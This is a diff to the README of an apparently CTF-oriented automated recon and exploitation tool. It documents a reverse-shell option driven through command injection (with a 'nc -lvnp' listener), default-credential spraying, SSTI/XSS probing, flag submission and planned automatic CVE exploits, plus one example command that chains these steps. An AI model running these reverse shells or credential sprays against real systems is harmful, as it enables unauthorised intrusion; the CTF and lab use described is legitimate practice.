@@ -91,6 +91,9 @@ python3 run.py advise vsftpd
 | `--report FILE` | write a Markdown report of the run |
 | `--targets FILE` | one target per line |
 | `--fast` | quick sweep: shorter timeout, skip the retry pass |
+| `--shell LHOST:LPORT` | fire a reverse shell through confirmed command-injection |
+| `--submit "CMD"` | pipe captured flags to a submitter command |
+| `--no-memory` | don't read/write per-host memory |
 | `--timeout N` / `--workers N` | tune for slow VPNs (`--workers` = scan concurrency) |
 | `--ports 1-2000` | custom port range |
 
@@ -146,11 +149,41 @@ port, a probe, a CVE or a command without touching the logic.
 - ⚡ Bounded `nmap` version scan (`--max-retries 1 --host-timeout 60s`) so one slow
   service can't stall `--auto`.
 
-## Roadmap (v4)
+## v3.2 (current)
 
-- Parse more tool outputs (SNMP, LDAP, RPC) into the credstore
-- Auto-run easy CVE exploits
-- Per-host session memory across runs
+- 🚀 **Parallel `--auto`** — nmap, gobuster, enum4linux and FTP harvest run
+  concurrently instead of one after another (thread-safe credential store).
+- 🧠 **Per-host memory** — every run is saved to `~/.reconx/<host>.json`; a re-run
+  shows a one-line recall of what was found before (`--no-memory` to disable).
+- 💥 **More web detection** — reflected **XSS** and **SSTI** (`{{7*7}}`) added to the
+  probe, alongside SQLi / LFI / command-injection.
+- 🐚 **Auto reverse-shell** — `--shell LHOST:LPORT` fires a reverse shell through a
+  confirmed command-injection (start `nc -lvnp` first).
+- 🚩 **Flag capture + submit** — all flags found are collected, saved to
+  `flags_<host>.txt`, and (with `--submit "CMD"`) piped to your farm submitter.
+
+```bash
+# attack-defense: scan, loot, auto-exploit, submit flags to the farm
+python3 run.py 10.0.0.5 --auto --loot --shell 10.8.1.5:4444 --submit "python3 submitter.py"
+```
+
+## v3.3 (current)
+
+- ⚡ **Parallel multi-target** — scan many hosts at once with clean per-host output
+  (`--parallel N`, auto by default).
+- 🌐 **Wider enumeration** — SNMP (`snmpwalk`), NFS (`showmount`), and
+  unauthenticated **Redis** (pure-stdlib socket) folded into `--auto`.
+- 🔑 **Default-credential spray** — classic weak logins (admin/admin, root/toor…)
+  tried on FTP automatically.
+- 🧠 **Smarter `➤ NEXT`** — every run ends with the single highest-value next move
+  and the exact command to run it (RCE → shell, SQLi → sqlmap, creds → login…).
+- 🙂 **Friendlier** — ASCII banner, per-run timing, and a one-line TL;DR summary.
+
+## Roadmap (v5)
+
+- Parse LDAP / RPC output into the credstore
+- Auto-run easy CVE exploits (vsftpd backdoor, Samba usermap)
+- Default-credential spraying for web logins
 
 ---
 
